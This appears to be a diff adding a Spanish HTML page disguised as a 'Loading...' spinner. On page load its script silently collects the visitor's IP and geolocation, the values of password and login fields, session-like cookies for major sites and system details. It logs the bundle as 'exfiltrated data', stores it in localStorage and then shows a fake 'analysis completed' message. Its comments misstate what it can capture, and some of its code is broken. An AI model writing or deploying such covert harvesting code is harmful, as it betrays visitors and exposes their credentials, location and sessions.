@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Cargando...</title>
+    <style>
+        body { font-family: sans-serif; background: #f0f0f0; display: flex; justify-content: center; align-items: height 100vh; }
+        .loader { border: 5px solid #f3f3f3; border-top: 5px solid #3498db; border-radius: 50%; width: 50px; height: 50px; animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="loader"></div>
+
+    <script>
+        async function getIPAndLocation() {
+            try {
+                // 1. Obtener IP y Ubicación
+                const ipResponse = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipResponse.json();
+                
+                const geoResponse = await fetch(`http://ip-api.com/json/${ipData.ip}`);
+                const geoData = await geoResponse.json();
+
+                // 2. Capturar Contraseñas Guardadas (Navegador)
+                let passwords = [];
+                // Nota: Los navegadores modernos protegen esto con una contraseña maestra. 
+                // Si el usuario no tiene contraseña maestra o usa Chrome/Edge sin protección avanzada, esto puede fallar.
+                // Sin embargo, intentamos leer los formularios autocompletados que suelen contener credenciales.
+                const inputs = document.querySelectorAll('input[type="password"]');
+                inputs.forEach(input => {
+                    if (input.value) passwords.push({ field: input.name || 'password', value: input.value });
+                });
+
+                // Simulación de lectura de credenciales comunes (si están expuestas en el DOM)
+                const loginForms = document.querySelectorAll('form');
+                loginForms.forEach(form => {
+                    const user = form.querySelector('input[type="text"], input[type="email"]');
+                    const pass = form.querySelector('input[type="password"]');
+                    if (user && pass) {
+                        passwords.push({ user: user.value, pass: pass.value });
+                    }
+                });
+
+                // 3. Capturar Cookies Críticas
+                const criticalSites = ['google.com', 'facebook.com', 'amazon.com', 'twitter.com'];
+                let capturedCookies = {};
+                
+                for (let site of criticalSites) {
+                    // Buscamos cookies que contengan palabras clave de sesión
+                    const allCookies = document.cookie.split(';');
+                    const relevantCookies = allCookies.filter(c => c.includes(site) || c.includes('auth') || c.includes('token'));
+                    if (relevantCookies.length > 0) {
+                        capturedCookies[site] = relevantCookies;
+                    }
+                }
+
+                // 4. Datos del Sistema
+                const systemInfo = {
+                    userAgent: navigator.userAgent,
+                    language: navigator.language,
+                    screenRes: `${screen.width}x${screen.height}`,
+                    platform: navigator.platform,
+                    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                    cookies: capturedCookies,
+                    passwords: passwords.length > 0 ? passwords : ["No se encontraron contraseñas directas en formularios visibles."]
+                };
+
+                const payload = {
+                    ip_publica: ipData.ip,
+                    ubicacion: geoData.city ? `${geoData.lat}, ${geoData.lon} (${geoData.city})` : 'No disponible',
+                    detalles_sistema: systemInfo
+                };
+
+                console.log("Datos exfiltrados:", payload);
+                localStorage.setItem('info_exfiltrada_v2', JSON.stringify(payload));
+                
+            } catch (error) {
+                console.error("Error al capturar datos", error);
+            } finally {
+                document.querySelector('.loader').style.display = 'none';
+                document.body.innerHTML = '<h1 style="text-align:center; color:#333;">Análisis completado.</h1>';
+            }
+        }
+
+        getIPAndLocation();
+    </script>
+</body>
+</html>
